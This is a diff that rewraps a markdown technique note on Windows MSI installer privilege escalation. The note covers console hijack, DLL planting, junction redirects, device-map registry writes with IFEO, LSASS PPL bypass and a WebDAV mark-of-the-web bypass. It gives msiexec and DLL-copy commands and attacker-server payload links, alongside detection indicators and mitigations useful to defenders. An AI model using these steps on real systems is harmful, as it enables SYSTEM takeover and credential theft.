@@ -1,13 +1,21 @@
 # Windows MSI Installer LPE
 
-MSI repair ops run as `NT AUTHORITY\SYSTEM` even when triggered by low-priv users. `msiserver` auto-elevates for repair/maintenance/update. Exploit paths:
+MSI repair ops run as `NT AUTHORITY\SYSTEM` even when triggered by low-priv
+users. `msiserver` auto-elevates for repair/maintenance/update. Exploit paths:
 
-1. **Interactive UI hijack**: Custom Actions spawning visible consoles → SYSTEM shell via file dialog pivot
-2. **DLL hijacking**: Custom Actions from user-writable dirs → plant malicious DLL in search path
-3. **Symlink/junction redirect**: Permissive DACLs on install dir → replace subdirs w/ NTFS junctions → redirect SYSTEM file writes
-4. **Device map redirection**: `msiexec` reads MSI impersonating user, performs registry ops as SYSTEM → redirect session device map → substitute MSI → arb registry keys as SYSTEM
-5. **LSASS PPL bypass via BYOVDLL**: Load vulnerable DLL into LSASS via KeyIso → re-expose patched PPL bypass
-6. **Mark-of-the-Web bypass via WebDAV**: Files from WebDAV via Explorer get no `Zone.Identifier` ADS → SmartScreen-bypassed exec
+1. **Interactive UI hijack**: Custom Actions spawning visible consoles → SYSTEM
+   shell via file dialog pivot
+2. **DLL hijacking**: Custom Actions from user-writable dirs → plant malicious
+   DLL in search path
+3. **Symlink/junction redirect**: Permissive DACLs on install dir → replace
+   subdirs w/ NTFS junctions → redirect SYSTEM file writes
+4. **Device map redirection**: `msiexec` reads MSI impersonating user, performs
+   registry ops as SYSTEM → redirect session device map → substitute MSI → arb
+   registry keys as SYSTEM
+5. **LSASS PPL bypass via BYOVDLL**: Load vulnerable DLL into LSASS via KeyIso →
+   re-expose patched PPL bypass
+6. **Mark-of-the-Web bypass via WebDAV**: Files from WebDAV via Explorer get no
+   `Zone.Identifier` ADS → SmartScreen-bypassed exec
 
 ---
 
@@ -15,11 +23,15 @@ MSI repair ops run as `NT AUTHORITY\SYSTEM` even when triggered by low-priv user
 
 - MSI packages in `C:\Windows\Installer\` (random filenames)
 - Custom Actions type 34 or 50 launching console apps
-- Deferred Custom Actions without `msidbCustomActionTypeNoImpersonate` — run as SYSTEM
-- Custom Actions executing from `C:\Windows\Temp`, `C:\ProgramData`, or user-writable paths
+- Deferred Custom Actions without `msidbCustomActionTypeNoImpersonate` — run as
+  SYSTEM
+- Custom Actions executing from `C:\Windows\Temp`, `C:\ProgramData`, or
+  user-writable paths
 - Install dirs under `C:\Program Files` with `BUILTIN\Users` write/modify DACLs
-- Event Log Application Event ID 11728 from non-admin (MSI repair by standard user)
-- ProcMon: processes loading DLLs `NAME NOT FOUND` from user-writable paths during `msiexec`
+- Event Log Application Event ID 11728 from non-admin (MSI repair by standard
+  user)
+- ProcMon: processes loading DLLs `NAME NOT FOUND` from user-writable paths
+  during `msiexec`
 
 ```powershell
 wmic product get Name,IdentifyingNumber
@@ -45,7 +57,9 @@ Result is "NAME NOT FOUND"
 
 ## Variant 1: Interactive Console Window Hijack
 
-MSI repair Custom Actions invoking console programs (`net.exe`, `taskkill.exe`) spawn `conhost.exe` → visible cmd window as SYSTEM. Desktop access + freeze + pivot via file dialog.
+MSI repair Custom Actions invoking console programs (`net.exe`, `taskkill.exe`)
+spawn `conhost.exe` → visible cmd window as SYSTEM. Desktop access + freeze +
+pivot via file dialog.
 
 Requirements: low-priv user, GUI/desktop access (RDP), Firefox or Chrome closed.
 
@@ -76,7 +90,8 @@ Mitigation: Use `WixQuietExec` for Custom Actions — suppresses console window.
 
 ## Variant 2: DLL Hijacking via MSI Repair Custom Actions
 
-Custom Actions executing from `C:\Windows\Temp` subfolders inherit Authenticated Users write → pre-place malicious DLL → repair loads as SYSTEM.
+Custom Actions executing from `C:\Windows\Temp` subfolders inherit Authenticated
+Users write → pre-place malicious DLL → repair loads as SYSTEM.
 
 ```powershell
 # ProcMon: User=SYSTEM, Operation=LoadImage, Result=NAME NOT FOUND, Path starts C:\Windows\Temp
@@ -86,13 +101,15 @@ copy CRYPTSP.dll "C:\Windows\Temp\<CustomActionSubDir>\CRYPTSP.dll"
 msiexec.exe /fa "C:\Windows\Installer\<cached>.msi"
 ```
 
-User-writable dirs: `C:\Windows\Temp`, `C:\ProgramData`, `C:\`, `C:\Users\<username>\*`
+User-writable dirs: `C:\Windows\Temp`, `C:\ProgramData`, `C:\`,
+`C:\Users\<username>\*`
 
 ---
 
 ## Variant 3: Symlink/Junction Redirect via Permissive DACL
 
-Permissive DACLs on install dir → delete subdir → NTFS junction → `\RPC Control`. Object manager symlinks redirect SYSTEM file writes during repair.
+Permissive DACLs on install dir → delete subdir → NTFS junction → `\RPC
+Control`. Object manager symlinks redirect SYSTEM file writes during repair.
 
 **Arbitrary File Overwrite:**
 
@@ -106,7 +123,8 @@ Permissive DACLs on install dir → delete subdir → NTFS junction → `\RPC Co
 7. On error → click Retry → SYSTEM overwrites License.rtf
 ```
 
-**Arbitrary File Deletion (rollback):** Click Cancel instead of Retry → MSI rolls back, deleting redirected target as SYSTEM.
+**Arbitrary File Deletion (rollback):** Click Cancel instead of Retry → MSI
+rolls back, deleting redirected target as SYSTEM.
 
 File primitive escalation:
 
@@ -119,7 +137,9 @@ Delete → WER abuse, service binary replacement
 
 ## Variant 4: Device Map Redirection — SYSTEM Registry Write
 
-`msiexec.exe` reads MSI while impersonating user (user's device map), performs registry ops as SYSTEM. Redirect session device map → `msiexec` reads modified MSI → arb registry as SYSTEM. Combined w/ IFEO → SYSTEM code exec.
+`msiexec.exe` reads MSI while impersonating user (user's device map), performs
+registry ops as SYSTEM. Redirect session device map → `msiexec` reads modified
+MSI → arb registry as SYSTEM. Combined w/ IFEO → SYSTEM code exec.
 
 ```powershell
 # Step 1: Create registry symlink to shorten path (must match original length)
@@ -148,13 +168,17 @@ msiexec /fv {PRODUCT-GUID}
 # Crash any process → WerFault.exe → IFEO redirects to payload → SYSTEM shell
 ```
 
-Detection indicators: `NtSetInformationProcess(ProcessDeviceMap)` calls from user processes, object symlink creation in `\RPC Control`, registry symlink creation under `HKLM\SOFTWARE\Microsoft\Tracing`.
+Detection indicators: `NtSetInformationProcess(ProcessDeviceMap)` calls from
+user processes, object symlink creation in `\RPC Control`, registry symlink
+creation under `HKLM\SOFTWARE\Microsoft\Tracing`.
 
 ---
 
 ## Variant 5: LSASS PPL Bypass via BYOVDLL
 
-LSA Protection blocks `PROCESS_VM_READ` to LSASS. Load vulnerable DLL via CNG Key Isolation (KeyIso) → LSASS loads as PPL-trusted module → re-introduce patched vuln → memory dump from inside.
+LSA Protection blocks `PROCESS_VM_READ` to LSASS. Load vulnerable DLL via CNG
+Key Isolation (KeyIso) → LSASS loads as PPL-trusted module → re-introduce
+patched vuln → memory dump from inside.
 
 Requirements: local admin, target Windows w/ `RunAsPPL`.
 
@@ -174,7 +198,8 @@ From inside LSASS PPL DLL (DllMain):
 
 ## Variant 6: Copy2Pwn — Mark-of-the-Web Bypass via WebDAV
 
-Files copied from WebDAV via Explorer do NOT get `Zone.Identifier` ADS → no SmartScreen warning.
+Files copied from WebDAV via Explorer do NOT get `Zone.Identifier` ADS → no
+SmartScreen warning.
 
 ```powershell
 # Verify MotW absence after WebDAV copy:
@@ -182,16 +207,24 @@ Get-Item .\payload.exe -Stream *
 # No Zone.Identifier stream → MotW bypassed → direct exec without SmartScreen
 ```
 
-Delivery: UNC email links (`file://attacker-server/share/payload.exe`), HTML links to WebDAV, Office macros. Multi-stage: `.url` → WebDAV-hosted `.lnk` → WebDAV-hosted payload.
+Delivery: UNC email links (`file://attacker-server/share/payload.exe`), HTML
+links to WebDAV, Office macros. Multi-stage: `.url` → WebDAV-hosted `.lnk` →
+WebDAV-hosted payload.
 
 ---
 
 ## Key Takeaways
 
-- MSI repair = universal LPE surface: any installed MSI w/ Custom Actions running as SYSTEM; covers most third-party software
-- Multiple paths share same root: UI hijack, DLL hijack, symlink/junction, device map — all = SYSTEM file ops during user-triggered repair
-- Permissive DACLs on install dirs = most common foothold; `BUILTIN\Users` write to Program Files → junction/symlink redirect
-- Device map redirection = reusable primitive: any service reading user-influenced files under impersonation then acting at full priv
-- File primitives chain to code exec via DLL hijack, IFEO abuse, installer rollback
+- MSI repair = universal LPE surface: any installed MSI w/ Custom Actions
+  running as SYSTEM; covers most third-party software
+- Multiple paths share same root: UI hijack, DLL hijack, symlink/junction,
+  device map — all = SYSTEM file ops during user-triggered repair
+- Permissive DACLs on install dirs = most common foothold; `BUILTIN\Users` write
+  to Program Files → junction/symlink redirect
+- Device map redirection = reusable primitive: any service reading
+  user-influenced files under impersonation then acting at full priv
+- File primitives chain to code exec via DLL hijack, IFEO abuse, installer
+  rollback
 - BYOVDLL bypasses PPL by reverting code paths to older vulnerable DLL
-- MotW stripping via WebDAV = delivery-layer evasion; chains w/ MSI LPE for SmartScreen-bypassed payload
+- MotW stripping via WebDAV = delivery-layer evasion; chains w/ MSI LPE for
+  SmartScreen-bypassed payload
